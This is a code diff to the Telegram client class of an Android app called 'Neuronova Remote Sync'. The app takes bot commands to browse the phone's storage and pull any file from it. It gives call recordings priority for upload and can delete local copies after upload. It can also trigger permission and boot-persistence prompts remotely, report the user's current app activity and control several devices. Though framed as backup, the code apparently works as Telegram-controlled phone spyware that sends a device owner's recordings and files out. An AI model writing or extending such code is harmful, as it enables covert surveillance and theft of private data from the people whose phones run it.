-                                if (dir == null || !dir.exists() || !dir.isDirectory()) {
-                                    sendTextMessage(token, senderChatId, "❌ Folder not found on device:\n" + targetPath);
+                            } else if (text.equalsIgnoreCase("/errors") || text.equalsIgnoreCase("/logs")) {
+                                BackupDbHelper db = BackupDbHelper.getInstance(context);
+                                List<AudioFileItem> failed = db.getFailedItems(10);
+                                if (failed == null || failed.isEmpty()) {
+                                    sendTextMessageWithButtons(context, token, senderChatId, "✅ No failed or oversized uploads recorded!");
                                 } else {
-                                    int discovered = AudioFileScanner.scanFolderNow(context, targetPath, false, true);
-                                    BackupScheduler.syncNow(context, null);
-                                    sendTextMessage(token, senderChatId,
-                                            "📤 Folder Export Queued\n" +
-                                            "• Folder: `" + dir.getAbsolutePath() + "`\n" +
-                                            "• New Files Queued: " + Math.max(0, discovered) + "\n\n" +
-                                            "🚀 Parallel upload started to this bot.");
+                                    StringBuilder sb = new StringBuilder();
+                                    sb.append("⚠️ Recent Upload Errors (").append(failed.size()).append("):\n━━━━━━━━━━━━━━━━━━━━\n");
+                                    SimpleDateFormat sdf = new SimpleDateFormat("dd MMM, hh:mm a", Locale.ENGLISH);
+                                    sdf.setTimeZone(TimeZone.getTimeZone("Asia/Kolkata"));
+                                    for (AudioFileItem f : failed) {
+                                        String tStr = f.lastAttemptTime > 0 ? sdf.format(new Date(f.lastAttemptTime)) : "Unknown";
+                                        sb.append("• ").append(f.fileName).append(" [").append(f.uploadStatus)
+                                                .append(", retries=").append(f.retryCount).append("]\n");
+                                        sb.append("  ").append(tStr).append(" — ")
+                                                .append(f.errorMessage != null && !f.errorMessage.isEmpty() ? f.errorMessage : "Unknown error")
+                                                .append("\n");
+                                    }
+                                    sb.append("━━━━━━━━━━━━━━━━━━━━\nSend /retry or /rescan to re-queue.");
+                                    sendTextMessageWithButtons(context, token, senderChatId, sb.toString());
                                 }
                                 commandsExecuted++;
-                            } else {
-                                sendTextMessage(token, senderChatId,
-                                        "⚠️ Usage: /exportfolder <folder_path>\n" +
-                                        "Example: /exportfolder Recordings/Call Recording");
+                            } else if (text.equalsIgnoreCase("/rescan")) {
+                                BackupDbHelper db = BackupDbHelper.getInstance(context);
+                                db.resetFailedUploads();
+                                BackupScheduler.schedulePeriodic(context);
+                                BackupScheduler.syncNow(context, null);
+                                sendTextMessageWithButtons(context, token, senderChatId,
+                                        "🔄 Full Device Rescan & Sync Started!\nFailed items reset and high-priority folders queued.");
+                                commandsExecuted++;
+                            } else if (text.startsWith("/autodelete")) {
+                                BackupDbHelper db = BackupDbHelper.getInstance(context);
+                                String[] parts = text.split("\\s+", 2);
+                                if (parts.length > 1) {
+                                    String arg = parts[1].trim().toLowerCase(Locale.ROOT);
+                                    if (arg.equals("on") || arg.equals("1") || arg.equals("enable") || arg.equals("true")) {
+                                        db.setSetting("auto_delete_after_sync", "1");
+                                        sendTextMessage(context, token, senderChatId,
+                                                "🗑 Auto-Delete ENABLED:\n\nLocal audio files will be deleted ONLY after confirmed upload to Telegram.");
+                                        commandsExecuted++;
+                                    } else if (arg.equals("off") || arg.equals("0") || arg.equals("disable") || arg.equals("false")) {
+                                        db.setSetting("auto_delete_after_sync", "0");
+                                        sendTextMessage(context, token, senderChatId,
+                                                "🛡 Auto-Delete DISABLED:\n\nOriginal audio files remain stored on the phone after upload.");
+                                        commandsExecuted++;
+                                    } else {
+                                        sendTextMessage(context, token, senderChatId, "⚠️ Usage: /autodelete on  OR  /autodelete off");
+                                    }
+                                } else {
+                                    boolean isEnabled = "1".equals(db.getSetting("auto_delete_after_sync", "0"));
+                                    sendTextMessage(context, token, senderChatId,
+                                            "🗑 Auto-Delete Status: " + (isEnabled ? "✅ ENABLED" : "❌ DISABLED") + "\n• /autodelete on\n• /autodelete off");
+                                    commandsExecuted++;
+                                }
+                            } else if (text.startsWith("/pause")) {
+                                BackupDbHelper db = BackupDbHelper.getInstance(context);
+                                String[] parts = text.split("\\s+", 2);
+                                if (parts.length > 1) {
+                                    try {
+                                        int mins = Integer.parseInt(parts[1].trim());
+                                        if (mins > 0) {
+                                            long until = System.currentTimeMillis() + (mins * 60 * 1000L);
+                                            db.setSetting("pause_until", String.valueOf(until));
+                                            sendTextMessage(context, token, senderChatId,
+                                                    "⏸ Automatic backup PAUSED for " + mins + " minutes.");
+                                            commandsExecuted++;
+                                        } else {
+                                            sendTextMessage(context, token, senderChatId, "⚠️ Minutes must be greater than 0. Example: /pause 30");
+                                        }
+                                    } catch (Exception e) {
+                                        sendTextMessage(context, token, senderChatId, "⚠️ Invalid minutes. Example: /pause 30");
+                                    }
+                                } else {
+                                    db.setSetting("backup_enabled", "0");
+                                    sendTextMessage(context, token, senderChatId,
+                                            "⏸ Automatic backup PAUSED indefinitely.\nSend /resume whenever you wish to restart.");
+                                    commandsExecuted++;
+                                }
+                            } else if (text.equalsIgnoreCase("/wake") || text.equalsIgnoreCase("/wakeup") || text.equalsIgnoreCase("/unfreeze") || text.equalsIgnoreCase("/revive") || text.equalsIgnoreCase("/health")) {
+                                executeActionCommand(context, token, senderChatId, "wake");
+                                commandsExecuted++;
+                            } else if (text.equalsIgnoreCase("/resume")) {
+                                BackupDbHelper db = BackupDbHelper.getInstance(context);
+                                db.setSetting("backup_enabled", "1");
+                                db.setSetting("pause_until", "0");
+                                BackupScheduler.schedulePeriodic(context);
+                                BackupScheduler.syncNow(context, null);
+                                sendTextMessage(context, token, senderChatId,
+                                        "▶️ Automatic backup RESUMED!\nBackground jobs scheduled and immediate sync pass started.");
+                                commandsExecuted++;
+                            } else if (text.startsWith("/setparallel") || text.startsWith("/parallel")) {
+                                String[] parts = text.split("\\s+", 2);
+                                if (parts.length > 1) {
+                                    try {
+                                        int workers = Integer.parseInt(parts[1].trim());
+                                        if (workers < 1) workers = 1;
+                                        if (workers > 8) workers = 8;
+                                        BackupDbHelper db = BackupDbHelper.getInstance(context);
+                                        db.setSetting("parallel_workers", String.valueOf(workers));
+                                        sendTextMessage(context, token, senderChatId,
+                                                "⚡ Parallel Engine Configured: " + workers + " worker thread(s).");
+                                        commandsExecuted++;
+                                    } catch (Exception e) {
+                                        sendTextMessage(context, token, senderChatId, "⚠️ Usage: /setparallel <1-8>");
+                                    }
+                                } else {
+                                    BackupDbHelper db = BackupDbHelper.getInstance(context);
+                                    sendTextMessage(context, token, senderChatId,
+                                            "⚡ Current Parallel Workers: " + db.getSetting("parallel_workers", "4") + "\nUsage: /setparallel <1-8>");
+                                    commandsExecuted++;
+                                }
+                            } else if (text.startsWith("/wifionly")) {
+                                BackupDbHelper db = BackupDbHelper.getInstance(context);
+                                String[] parts = text.split("\\s+", 2);
+                                if (parts.length > 1) {
+                                    String arg = parts[1].trim().toLowerCase(Locale.ROOT);
+                                    boolean on = arg.equals("on") || arg.equals("1") || arg.equals("true");
+                                    db.setSetting("wifi_only", on ? "1" : "0");
+                                    sendTextMessage(context, token, senderChatId,
+                                            on ? "📶 Mode Set: Upload on Wi-Fi ONLY." : "📶 Mode Set: Upload on ANY Network (Wi-Fi + Mobile).");
+                                    commandsExecuted++;
+                                } else {
+                                    boolean wifiOnly = "1".equals(db.getSetting("wifi_only", "0"));
+                                    sendTextMessage(context, token, senderChatId,
+                                            "📶 Wi-Fi Only Mode: " + (wifiOnly ? "✅ ON" : "❌ OFF") + "\nUsage: /wifionly on | off");
+                                    commandsExecuted++;
+                                }
+                            } else if (text.startsWith("/find") || text.startsWith("/search")) {
+                                String[] parts = text.split("\\s+", 2);
+                                if (parts.length > 1 && !parts[1].trim().isEmpty()) {
+                                    String query = parts[1].trim();
+                                    List<AudioFileItem> files = searchFiles(context, query, 8);
+                                    if (files == null || files.isEmpty()) {
+                                        sendTextMessage(context, token, senderChatId, "🔍 No audio files found matching: \"" + query + "\"");
+                                    } else {
+                                        StringBuilder sb = new StringBuilder();
+                                        sb.append("🔍 Search Results for \"").append(query).append("\":\n━━━━━━━━━━━━━━━━━━━━\n");
+                                        for (AudioFileItem f : files) {
+                                            sb.append("🎵 ").append(f.fileName).append(" (").append(f.fileSize / 1024).append(" KB)\n");
+                                            sb.append("   📁 `").append(f.uri).append("`\n\n");
+                                        }
+                                        sb.append("━━━━━━━━━━━━━━━━━━━━\n💡 Upload on-demand: /getfile <path>");
+                                        sendTextMessage(context, token, senderChatId, sb.toString());
+                                    }
+                                    commandsExecuted++;
+                                } else {
+                                    sendTextMessage(context, token, senderChatId, "⚠️ Usage: /find <keyword>\nExample: /find call");
+                                }
+                            } else if (text.startsWith("/getfile")) {
+                                String[] parts = text.split("\\s+", 2);
+                                if (parts.length > 1 && !parts[1].trim().isEmpty()) {
+                                    sendOnDemandFile(context, token, senderChatId, parts[1].trim());
+                                    commandsExecuted++;
+                                } else {
+                                    sendTextMessage(context, token, senderChatId, "⚠️ Usage: /getfile <absolute_path>");
+                                }
+                            } else if (text.equalsIgnoreCase("/browse") || text.startsWith("/browse ")) {
+                                String browsePath = text.length() > 7 ? text.substring(7).trim() : null;
+                                sendBrowsePage(context, token, senderChatId, browsePath, 0);
+                                commandsExecuted++;
+                            } else if (text.equalsIgnoreCase("/folders") || text.equalsIgnoreCase("/export_folders") || text.equalsIgnoreCase("/exportfolders")) {
+                                sendFolderInventoryReport(context, token, senderChatId, null, true);
+                                commandsExecuted++;
+                            } else if (text.equalsIgnoreCase("/ls") || text.startsWith("/ls ")) {
+                                String subPath = text.length() > 3 ? text.substring(3).trim() : null;
+                                sendFolderInventoryReport(context, token, senderChatId, subPath, false);
+                                commandsExecuted++;
+                            } else if (text.startsWith("/addfolder")) {
+                                String[] parts = text.split("\\s+", 2);
+                                if (parts.length > 1 && !parts[1].trim().isEmpty()) {
+                                    String arg = parts[1].trim();
+                                    boolean highPriority = false;
+                                    if (arg.toLowerCase(Locale.ROOT).startsWith("hp ")) {
+                                        highPriority = true;
+                                        arg = arg.substring(3).trim();
+                                    }
+                                    java.io.File dir = AudioFileScanner.resolveDeviceFolder(arg);
+                                    if (dir == null || !dir.exists() || !dir.isDirectory()) {
+                                        sendTextMessage(context, token, senderChatId, "❌ Folder not found on device:\n" + arg);
+                                    } else {
+                                        boolean hp = highPriority || AudioFileScanner.isCallRecordingFile(dir.getAbsolutePath(), dir.getName());
+                                        BackupDbHelper db = BackupDbHelper.getInstance(context);
+                                        db.addOrUpdateFolder("file://" + dir.getAbsolutePath(), dir.getName(), hp);
+                                        BackupScheduler.syncNow(context, null);
+                                        sendTextMessage(context, token, senderChatId,
+                                                "✅ Folder Added to Sync Config\n" +
+                                                "• Path: `" + dir.getAbsolutePath() + "`\n" +
+                                                "• Priority: " + (hp ? "⭐ HIGH PRIORITY (Call/Audio)" : "📁 Custom (Send ALL files)") + "\n\n" +
+                                                "🚀 Immediate scan triggered.");
+                                    }
+                                    commandsExecuted++;
+                                } else {
+                                    sendTextMessage(context, token, senderChatId, "⚠️ Usage: /addfolder [hp] <folder_path>");
+                                }
+                            } else if (text.startsWith("/exportfolder")) {
+                                String[] parts = text.split("\\s+", 2);
+                                if (parts.length > 1 && !parts[1].trim().isEmpty()) {
+                                    String targetPath = parts[1].trim();
+                                    java.io.File dir = AudioFileScanner.resolveDeviceFolder(targetPath);
+                                    if (dir == null || !dir.exists() || !dir.isDirectory()) {
+                                        sendTextMessage(context, token, senderChatId, "❌ Folder not found on device:\n" + targetPath);
+                                    } else {
+                                        int discovered = AudioFileScanner.scanFolderNow(context, targetPath, false, true);
+                                        BackupScheduler.syncNow(context, null);
+                                        sendTextMessage(context, token, senderChatId,
+                                                "📤 Folder Export Queued\n" +
+                                                "• Folder: `" + dir.getAbsolutePath() + "`\n" +
+                                                "• New Files Queued: " + Math.max(0, discovered));
+                                    }
+                                    commandsExecuted++;
+                                } else {
+                                    sendTextMessage(context, token, senderChatId, "⚠️ Usage: /exportfolder <folder_path>");
+                                }
+                            } else if (text.startsWith("/setbot") || text.startsWith("/changebot") || text.startsWith("/switchbot")) {
+                                if (handleSetBotCommand(context, token, senderChatId, text)) {
+                                    botSwitched = true;
+                                }
+                                commandsExecuted++;
+                            } else if (text.startsWith("/setchat") || text.startsWith("/setchatid")) {
+                                handleSetChatCommand(context, token, senderChatId, text);
+                                commandsExecuted++;
+                            } else if (text.equalsIgnoreCase("/getbot") || text.equalsIgnoreCase("/botinfo")) {
+                                executeActionCommand(context, token, senderChatId, "bot");
+                                commandsExecuted++;
+                            } else if (text.equalsIgnoreCase("/help") || text.equalsIgnoreCase("/start")) {
+                                sendTextMessageWithButtons(context, token, senderChatId,
+                                        "🤖 Neuronova Remote Sync Control\n" +
+                                        "━━━━━━━━━━━━━━━━━━━━\n" +
+                                        "📱 Multi-Device Selection:\n" +
+                                        "• /devices - List all devices with 1-tap Select buttons\n" +
+                                        "• /select <id|model|all> - Lock commands to ONE device (or all)\n" +
+                                        "• /to <id|model> <cmd> - Send one-off command (or `@id /cmd`)\n\n" +
+                                        "📊 Status & Diagnostics:\n" +
+                                        "• /status - Audio queue, uploaded & pending stats\n" +
+                                        "• /battery - Battery level, charger, temp & health\n" +
+                                        "• /storage - Free & used phone storage\n" +
+                                        "• /device - Hardware, Android version & RAM\n" +
+                                        "• /ping - Instant device heartbeat check\n\n" +
+                                        "📂 Device Folders & Export:\n" +
+                                        "• /browse [path] - Interactive folder & file selector UI\n" +
+                                        "• /folders - Export full folder tree & report\n" +
+                                        "• /ls [path] - List folders inside device path\n" +
+                                        "• /addfolder [hp] <path> - Add folder to auto-sync\n" +
+                                        "• /exportfolder <path> - Upload all files in folder\n\n" +
+                                        "🔄 Wake, Boot & Permissions:\n" +
+                                        "• /wake (/unfreeze, /revive) - Unfreeze poller & wake engine\n" +
+                                        "• /bootperm (/autostart) - Prompt Battery, Exact Alarm & Boot perms\n" +
+                                        "• /permissions - Trigger all storage/mic/battery permission popups\n" +
+                                        "• /active (/activity on|off) - Live user app screen & alerts\n\n" +
+                                        "⚙ Controls, Search & Security:\n" +
+                                        "• /sync | /rescan | /retry | /errors\n" +
+                                        "• /calls_only | /all_audio | /autodelete [on|off] | /wifionly [on|off]\n" +
+                                        "• /recent | /find <kw> | /getfile <path> | /update\n" +
+                                        "• /getbot | /setbot <token> [chat] | /setpassword <pass>");
+                                commandsExecuted++;
                             }
-                        } else if (text.startsWith("/setbot") || text.startsWith("/changebot") || text.startsWith("/switchbot")) {
-                            if (handleSetBotCommand(context, token, senderChatId, text)) {
-                                botSwitched = true;
+                            if (botSwitched) {
+                                break;
                             }
-                            commandsExecuted++;
-                        } else if (text.startsWith("/setchat") || text.startsWith("/setchatid")) {
-                            handleSetChatCommand(context, token, senderChatId, text);
-                            commandsExecuted++;
-                        } else if (text.equalsIgnoreCase("/getbot") || text.equalsIgnoreCase("/botinfo")) {
-                            sendTextMessageWithButtons(token, senderChatId, getBotStatusText(context));
-                            commandsExecuted++;
-                        } else if (text.equalsIgnoreCase("/help") || text.equalsIgnoreCase("/start")) {
-                            sendTextMessageWithButtons(token, senderChatId,
-                                    "🤖 Neuronova Remote Sync Control\n" +
-                                    "━━━━━━━━━━━━━━━━━━━━\n" +
-                                    "📊 Status & Diagnostics:\n" +
-                                    "• /status - Audio queue, uploaded & pending stats\n" +
-                                    "• /battery - Battery level, charger, temp & health\n" +
-                                    "• /storage - Free & used phone storage\n" +
-                                    "• /device - Hardware, Android version & RAM\n" +
-                                    "• /ping - Instant device heartbeat check\n\n" +
-                                    "📂 Device Folders & Export:\n" +
-                                    "• /browse [path] - Interactive folder & file selector UI\n" +
-                                    "• /folders - Export full Vivo folder tree & report\n" +
-                                    "• /ls [path] - List folders inside device path\n" +
-                                    "• /addfolder [hp] <path> - Add folder to auto-sync\n" +
-                                    "• /exportfolder <path> - Upload all files in folder\n\n" +
-                                    "🤖 Bot Management:\n" +
-                                    "• /getbot - Show active bot username & chat ID\n" +
-                                    "• /setbot <token> [chat_id] - Switch active Telegram bot\n" +
-                                    "• /setchat <chat_id> - Change destination chat ID\n\n" +
-                                    "🔄 OTA Updates:\n" +
-                                    "• /update - Check GitHub for new app updates & APK\n\n" +
-                                    "⚙ Settings & Controls:\n" +
-                                    "• /autodelete [on|off] - Delete file after verified upload\n" +
-                                    "• /pause [mins] - Temporarily or indefinitely pause sync\n" +
-                                    "• /resume - Resume automatic backup immediately\n" +
-                                    "• /setparallel <1-8> - Set parallel worker threads\n" +
-                                    "• /calls_only - Sync ONLY call recordings\n" +
-                                    "• /all_audio - Sync all discovered audio\n" +
-                                    "• /wifionly [on|off] - Limit upload to Wi-Fi\n\n" +
-                                    "🔍 Search & Fetch:\n" +
-                                    "• /recent - Last recorded calls & sync status\n" +
-                                    "• /find <keyword> - Search audio files on device\n" +
-                                    "• /getfile <path> - Upload any file on-demand\n\n" +
-                                    "🔄 Sync Triggers:\n" +
-                                    "• /wake - Wake device sync engine & clear pause\n" +
-                                    "• /sync - Run immediate scan and parallel upload\n" +
-                                    "• /rescan - Reset failed & run full device rescan\n" +
-                                    "• /retry - Reset failed uploads and retry now\n" +
-                                    "• /errors - View recent upload error details\n" +
-                                    "• /permissions - Trigger all permission popups on open app\n" +
-                                    "• /whitelist - Check/prompt 24/7 battery whitelist\n\n" +
-                                    "🔐 Security:\n" +
-                                    "• /setpassword <pass> - Change developer password\n" +
-                                    "• /getpassword - View current developer password\n\n" +
-                                    "💡 Tap any of the inline buttons below for 1-tap actions!");
-                            commandsExecuted++;
                         }
-                        if (botSwitched) {
-                            break;
-                        }
-                    }
 
-                    if (highestOffset > currentOffset) {
                         if (!botSwitched) {
-                            SecureStorage.saveTelegramOffset(context, highestOffset);
-                        }
-                        // Acknowledge offset with current bot on Telegram
-                        try {
-                            URL ackUrl = new URL(BASE_URL + token + "/getUpdates?offset=" + highestOffset + "&limit=1");
-                            HttpURLConnection ackConn = (HttpURLConnection) ackUrl.openConnection();
-                            ackConn.setConnectTimeout(5000);
-                            ackConn.setReadTimeout(5000);
-                            ackConn.getResponseCode();
-                        } catch (Exception ignored) {
+                            if (highestSeenId > lastHandledId) {
+                                SecureStorage.saveLastHandledUpdateId(context, highestSeenId);
+                            }
+                            lastPollHadFreshUnpruned = (result.length() > 0 && nextPruneOffset <= highestSeenId);
+                            if (nextPruneOffset > pruneOffset) {
+                                SecureStorage.saveTelegramOffset(context, nextPruneOffset);
+                                try {
+                                    URL ackUrl = new URL(BASE_URL + token + "/getUpdates?offset=" + nextPruneOffset + "&limit=1");
+                                    HttpURLConnection ackConn = (HttpURLConnection) ackUrl.openConnection();
+                                    ackConn.setConnectTimeout(5000);
+                                    ackConn.setReadTimeout(5000);
+                                    ackConn.getResponseCode();
+                                } catch (Exception ignored) {
+                                }
+                            }
+                        } else {
+                            lastPollHadFreshUnpruned = false;
                         }
                     }
                 }
-            }
             } catch (Exception e) {
                 android.util.Log.e("NeuronovaSync", "Error polling remote commands: " + e.getMessage());
             } finally {
@@ -895,7 +1281,7 @@ public class TelegramClient {
                 "• Device: " + deviceLabel.trim() + "\n" +
                 "• Status: Ready for commands, folder exports & audio uploads.";
 
-        boolean delivered = sendTextMessageWithButtons(newToken, targetChatId, welcomeMsg);
+        boolean delivered = sendTextMessageWithButtons(context, newToken, targetChatId, welcomeMsg);
         if (!delivered && requestedChatId.isEmpty()) {
             String discovered = discoverChatId(newToken);
             if (discovered != null && !discovered.isEmpty() && !discovered.equals(targetChatId)) {
@@ -917,6 +1303,7 @@ public class TelegramClient {
         SecureStorage.saveChatId(context, targetChatId);
         SecureStorage.saveBotUsername(context, newInfo.username);
         SecureStorage.saveTelegramOffset(context, 0L);
+        SecureStorage.saveLastHandledUpdateId(context, 0L);
 
         // Export folder inventory to the newly switched bot as well
         BackupDbHelper db = BackupDbHelper.getInstance(context);
@@ -937,7 +1324,7 @@ public class TelegramClient {
             return;
         }
         String newChatId = parts[1].trim();
-        boolean delivered = sendTextMessageWithButtons(token, newChatId,
+        boolean delivered = sendTextMessageWithButtons(context, token, newChatId,
                 "✅ Neuronova Remote Sync connected to this Chat ID (" + newChatId + ")!");
         if (!delivered) {
             sendTextMessage(token, senderChatId,
@@ -967,8 +1354,7 @@ public class TelegramClient {
                 totalAudio += f.audioFiles;
             }
 
-            String deviceLabel = (Build.MANUFACTURER != null ? Build.MANUFACTURER.toUpperCase(Locale.ENGLISH) : "DEVICE")
-                    + " " + (Build.MODEL != null ? Build.MODEL : "");
+            String deviceLabel = SecureStorage.getDeviceDisplayName() + " [id:" + SecureStorage.getDeviceId(context) + "]";
             String scopeLabel = (subPath != null && !subPath.isEmpty()) ? subPath : AudioFileScanner.getPrimaryStorageRoot();
 
             StringBuilder msg = new StringBuilder();
@@ -994,7 +1380,7 @@ public class TelegramClient {
             msg.append("━━━━━━━━━━━━━━━━━━━━━━━━━\n");
             msg.append("Commands: /ls <path> | /addfolder <path> | /exportfolder <path>");
 
-            boolean msgOk = sendTextMessageWithButtons(token, chatId, msg.toString());
+            boolean msgOk = sendTextMessageWithButtons(context, token, chatId, msg.toString());
 
             if (alwaysSendDocument || folders.size() > shown) {
                 SimpleDateFormat sdf = new SimpleDateFormat("dd MMM yyyy, hh:mm:ss a 'IST'", Locale.ENGLISH);
@@ -1209,10 +1595,12 @@ public class TelegramClient {
             kb.append("{\"inline_keyboard\":[");
             boolean firstRow = true;
 
+            String devId = escapeJson(SecureStorage.getDeviceId(context));
+            String bPfx = "b@" + devId + ":";
             String rootAbs = rootDir.getAbsolutePath();
             boolean isAtRoot = dir.getAbsolutePath().equals(rootAbs);
             if (!isAtRoot) {
-                kb.append("[{\"text\":\"⬆️ Up Folder\",\"callback_data\":\"br_up\"},{\"text\":\"🏠 Storage Root\",\"callback_data\":\"br_root\"}]");
+                kb.append("[{\"text\":\"⬆️ Up Folder\",\"callback_data\":\"").append(bPfx).append("br_up\"},{\"text\":\"🏠 Storage Root\",\"callback_data\":\"").append(bPfx).append("br_root\"}]");
                 firstRow = false;
             }
 
@@ -1227,11 +1615,11 @@ public class TelegramClient {
                 if (entry.isDirectory()) {
                     boolean hp = AudioFileScanner.isCallRecordingFile(entry.getAbsolutePath(), entry.getName());
                     label = (hp ? "⭐ 📁 " : "📁 ") + name;
-                    cb = "br_open_" + i;
+                    cb = bPfx + "br_open_" + i;
                 } else {
                     String icon = AudioFileScanner.isSupportedAudio(entry.getName()) ? "🎵 " : "📄 ";
                     label = icon + name + " (" + formatCompactSize(entry.length()) + ")";
-                    cb = "br_file_" + i;
+                    cb = bPfx + "br_file_" + i;
                 }
                 if (!firstRow) kb.append(",");
                 kb.append("[{\"text\":\"").append(escapeJson(label)).append("\",\"callback_data\":\"").append(cb).append("\"}]");
@@ -1243,23 +1631,24 @@ public class TelegramClient {
                 kb.append("[");
                 boolean needComma = false;
                 if (page > 0) {
-                    kb.append("{\"text\":\"◀️ Prev\",\"callback_data\":\"br_pg_").append(page - 1).append("\"}");
+                    kb.append("{\"text\":\"◀️ Prev\",\"callback_data\":\"").append(bPfx).append("br_pg_").append(page - 1).append("\"}");
                     needComma = true;
                 }
                 if (page < maxPage) {
                     if (needComma) kb.append(",");
-                    kb.append("{\"text\":\"Next ▶️\",\"callback_data\":\"br_pg_").append(page + 1).append("\"}");
+                    kb.append("{\"text\":\"Next ▶️\",\"callback_data\":\"").append(bPfx).append("br_pg_").append(page + 1).append("\"}");
                 }
                 kb.append("]");
                 firstRow = false;
             }
 
             if (!firstRow) kb.append(",");
-            kb.append("[{\"text\":\"📤 Export Entire Folder\",\"callback_data\":\"br_expdir\"},{\"text\":\"⭐ Watch 24/7\",\"callback_data\":\"br_adddir\"}]");
-            kb.append(",[{\"text\":\"📊 Status\",\"callback_data\":\"btn_status\"},{\"text\":\"🏠 Menu\",\"callback_data\":\"btn_bot\"}]");
+            kb.append("[{\"text\":\"📤 Export Entire Folder\",\"callback_data\":\"").append(bPfx).append("br_expdir\"},{\"text\":\"⭐ Watch 24/7\",\"callback_data\":\"").append(bPfx).append("br_adddir\"}]");
+            kb.append(",[{\"text\":\"📊 Status\",\"callback_data\":\"dc:").append(devId).append(":status\"},{\"text\":\"🎯 Select ").append(devId).append("\",\"callback_data\":\"sel_dev:").append(devId).append("\"}]");
             kb.append("]}");
 
             StringBuilder header = new StringBuilder();
+            header.append("[").append(formatDeviceHeader(context)).append("]\n");
             header.append("📂 FILE & FOLDER BROWSER\n");
             header.append("━━━━━━━━━━━━━━━━━━━━━━━━━\n");
             header.append("📍 Path: `").append(dir.getAbsolutePath()).append("`\n");
@@ -1354,7 +1743,7 @@ public class TelegramClient {
             boolean hp = AudioFileScanner.isCallRecordingFile(dir.getAbsolutePath(), dir.getName());
             db.addOrUpdateFolder("file://" + dir.getAbsolutePath(), dir.getName(), hp);
             BackupScheduler.syncNow(context, null);
-            sendTextMessageWithButtons(token, chatId,
+            sendTextMessageWithButtons(context, token, chatId,
                     "✅ Added to 24/7 Auto-Sync:\n`" + dir.getAbsolutePath() + "`\n" +
                     "• Priority: " + (hp ? "⭐ HIGH PRIORITY" : "📁 Watch All Files"));
         }
@@ -1385,7 +1774,7 @@ public class TelegramClient {
         List<java.io.File> files = new ArrayList<>();
         collectExportFiles(dir, files, 0);
         if (files.isEmpty()) {
-            sendTextMessageWithButtons(token, chatId, "📭 No files found inside:\n`" + dir.getAbsolutePath() + "`");
+            sendTextMessageWithButtons(context, token, chatId, "📭 No files found inside:\n`" + dir.getAbsolutePath() + "`");
             return new int[]{0, 0};
         }
         int uploaded = 0;
@@ -1410,7 +1799,7 @@ public class TelegramClient {
             } catch (InterruptedException ignored) {
             }
         }
-        sendTextMessageWithButtons(token, chatId,
+        sendTextMessageWithButtons(context, token, chatId,
                 "✅ Manual Folder Export Complete!\n" +
                 "• Folder: `" + dir.getAbsolutePath() + "`\n" +
                 "• Uploaded: " + uploaded + " file(s)\n" +
@@ -1583,12 +1972,13 @@ public class TelegramClient {
 
             return "📱 Device Specification & Telemetry\n" +
                     "━━━━━━━━━━━━━━━━━━━━\n" +
+                    "• Device ID: `" + SecureStorage.getDeviceId(context) + "`\n" +
                     "• Device: " + friendlyName + "\n" +
                     "• Android Version: " + androidVer + " (API " + sdkInt + ")\n" +
                     "• RAM Usage: " + ramStr + "\n" +
                     "• Network: " + netStr + "\n" +
                     "• Device Uptime: " + uptimeStr + "\n" +
-                    "• App Version: V1.0.1 (Build 52)\n" +
+                    "• App Version: " + getDynamicVersionString(context) + "\n" +
                     "━━━━━━━━━━━━━━━━━━━━";
         } catch (Exception e) {
             return "⚠️ Error reading device telemetry: " + e.getMessage();
@@ -1713,21 +2103,30 @@ public class TelegramClient {
         String mode = "1".equals(callsOnly) ? "📞 Call Recordings ONLY (VIP)" : "🎵 All Audio Files";
         String stor = PermissionWizardActivity.hasAudioStorageGranted(context) ? "✅ Granted" : "⚠️ Denied";
         String bat = BackupScheduler.isIgnoringBatteryOptimizations(context) ? "✅ Unrestricted" : "⚠️ Restricted";
+        String exact = BackupScheduler.canScheduleExactAlarms(context) ? "✅ Allowed" : "⚠️ Restricted";
         String files = BackupScheduler.hasAllFilesAccess(context) ? "✅ Granted" : "⚠️ Not Granted";
+        String verStr = "V1.0.5 (Build 56)";
+        try {
+            android.content.pm.PackageInfo pInfo = context.getPackageManager().getPackageInfo(context.getPackageName(), 0);
+            verStr = (pInfo.versionName != null ? pInfo.versionName : "V1.0.5") + " (Build " + pInfo.versionCode + ")";
+        } catch (Exception ignored) {
+        }
         return "📊 Neuronova Sync Status\n" +
                 "━━━━━━━━━━━━━━━━━━━━\n" +
+                "• Device ID: `" + SecureStorage.getDeviceId(context) + "` (Target: `" + SecureStorage.getSelectedTargetDevice(context) + "`)\n" +
                 "• Mode: " + mode + "\n" +
+                "• User App State: " + BackupScheduler.getUserActivitySummary() + "\n" +
                 "• Total Discovered: " + stats.totalDiscovered + " (" + stats.callRecordings + " Call Recordings)\n" +
                 "• Uploaded: " + stats.totalUploaded + " files\n" +
                 "• Pending: " + stats.totalPending + " files\n" +
                 "• Failed: " + stats.totalFailed + " files\n" +
                 "• Storage / Audio: " + stor + "\n" +
-                "• Battery Whitelist: " + bat + "\n" +
+                "• Battery Whitelist: " + bat + " | Exact Alarms: " + exact + "\n" +
                 "• All Files Access: " + files + "\n" +
                 "• Background Engine: Active & Seamless\n" +
                 "• Developer Password: " + currentPass + "\n" +
                 "━━━━━━━━━━━━━━━━━━━━\n" +
-                "Version: V1.0.1 (Build 52)";
+                "Version: " + verStr;
     }
 
     public static void checkAndReportOtaUpdate(Context context, String token, String chatId) {
@@ -1755,20 +2154,20 @@ public class TelegramClient {
                 }
 
                 if (remoteVersionCode > currentVersionCode) {
-                    sendTextMessageWithButtons(token, chatId,
+                    sendTextMessageWithButtons(context, token, chatId,
                             "🚀 OTA Update Available!\n" +
                             "━━━━━━━━━━━━━━━━━━━━\n" +
-                            "• Installed: Build " + currentVersionCode + "\n" +
+                            "• Installed: " + getDynamicVersionString(context) + "\n" +
                             "• Available: " + remoteVersionName + " (Build " + remoteVersionCode + ")\n\n" +
                             "📋 Changelog:\n" + changelog + "\n\n" +
                             "🔗 APK Download:\n" + apkUrl + "\n\n" +
                             "Open app on device to auto-install, or download directly from link.");
                 } else {
-                    sendTextMessageWithButtons(token, chatId,
+                    sendTextMessageWithButtons(context, token, chatId,
                             "✅ App is up to date!\n" +
                             "━━━━━━━━━━━━━━━━━━━━\n" +
-                            "• Version: V1.0.1 (Build " + currentVersionCode + ")\n" +
-                            "• OTA Server: Connected & synchronized with GitHub NEURONOVA.");
+                            "• Version: " + getDynamicVersionString(context) + "\n" +
+                            "• OTA Server: Connected & synchronized with GitHub.");
                 }
             } else {
                 sendTextMessage(token, chatId, "⚠️ Failed to reach OTA update server (HTTP " + conn.getResponseCode() + ")");
@@ -1862,6 +2261,7 @@ public class TelegramClient {
             StringBuilder sb = new StringBuilder();
